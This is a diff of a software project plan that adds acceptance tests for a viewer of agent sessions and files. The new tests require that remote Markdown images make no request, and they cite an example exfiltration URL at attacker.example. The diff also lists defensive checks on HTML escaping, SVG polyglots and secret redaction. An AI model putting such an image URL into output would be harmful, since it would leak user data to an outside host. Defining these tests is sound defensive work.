@@ -145,7 +145,7 @@ Scenario cues below refer to [§6](../../design-docs/design.md#6-user-scenarios)
 - **Depends on:** M-07.
 - **Owns:** Web, Sessions, DB, packages.
 - **Work:** Add claim and submit controls, committed live queue/history and cursor replay with reload fallback. Recheck admission on every update. Provide sanitized UI §§7–8 Markdown rendering for reuse in Files.
-- **Done when:** Bob claims, Edge closes (INV-1, INV-4, INV-8), Ubuntu `npm run test:integration -- browser`: same-origin claims/submissions succeed, cross-site forgeries change nothing. Repeat M-06's retry and fresh submission after takeover through Web. Cursor loss recovers once; invalidated browsers get no events. Verify redaction and withholding on live/replayed SDK and tool event fixtures. Conversation Preview/Code escapes raw HTML; only `http`, `https`, `mailto` links work.
+- **Done when:** Bob claims, Edge closes (INV-1, INV-4, INV-8), Ubuntu `npm run test:integration -- browser`: same-origin claims/submissions succeed, cross-site forgeries change nothing. Repeat M-06's retry and fresh submission after takeover through Web. Cursor loss recovers once; invalidated browsers get no events. Verify redaction and withholding on live/replayed SDK and tool event fixtures. Conversation Preview/Code escapes raw HTML; only `http`, `https`, `mailto` links work, and a remote Markdown image makes no request.
 
 #### M-09 · Resolve the author's grant on demand
 
@@ -204,7 +204,7 @@ Scenario cues below refer to [§6](../../design-docs/design.md#6-user-scenarios)
   - A synthetic secret in the artifact body appears unchanged in the viewer but never raw in PostgreSQL, logs or conversation.
   - After rebuild and restart, bookmarks for `report.md` and `report-2.md` each return the original unredacted file. Cross-session links work; outsiders see neither tree nor bytes. Redact filenames, metadata and viewer errors in DB, logs, live updates and error responses; withhold on forced failure.
   - Files under the wrong author's home or outside `files/` never appear and return not found, including through replaced links. Directories, FIFOs, sockets and devices cannot be served or stall reads; verify bounded refusal of oversized files. Non-text non-images list without serving.
-  - Direct URLs and Preview/Code escape raw HTML in Markdown and reject links outside `http`, `https`, `mailto`. No raw response can be sniffed into active content. HTML stays inert; SVG and HTML/SVG polyglots renamed `.png` or `.txt` neither execute nor load remote resources in either view or by direct URL.
+  - Direct URLs and Preview/Code escape raw HTML in Markdown and reject links outside `http`, `https`, `mailto`. Markdown images load from the session's artifact folders, while a remote image such as `https://attacker.example/collect?data=…` makes no request. No raw response can be sniffed into active content. HTML stays inert; SVG and HTML/SVG polyglots renamed `.png` or `.txt` neither execute nor load remote resources in either view or by direct URL.
 
 #### M-16 · Preview static HTML
 
@@ -314,3 +314,4 @@ Scenario cues below refer to [§6](../../design-docs/design.md#6-user-scenarios)
 - 2026-12-21 PLAN UPDATED IN PLACE — Applied round-9 D4 and D5 for eeb583e: the backup key is escrowed off the host, the restore drill uses only the off-host copy and that key, and failed checks stop the transfer.
 - 2026-12-21 PLAN UPDATED IN PLACE — Applied round-10 S1 for 27ab086: the escrowed key is the passphrase-wrapped bundle, owner-only and kept apart from its passphrase, the backup and the Windows agent machine; the drill runs in the isolated restore.
 - 2026-12-21 PLAN UPDATED IN PLACE — Applied the native review finding for 722949a: M-06 fixes the acronym-prefix masking gap in issue #31 and checks the three affected fields in stored metadata, audit details and cached payloads.
+- 2026-12-21 PLAN UPDATED IN PLACE — Applied the native review finding for a8f5cf0: UI §8 blocks remote Markdown images; M-08 and M-15 check that they make no request.
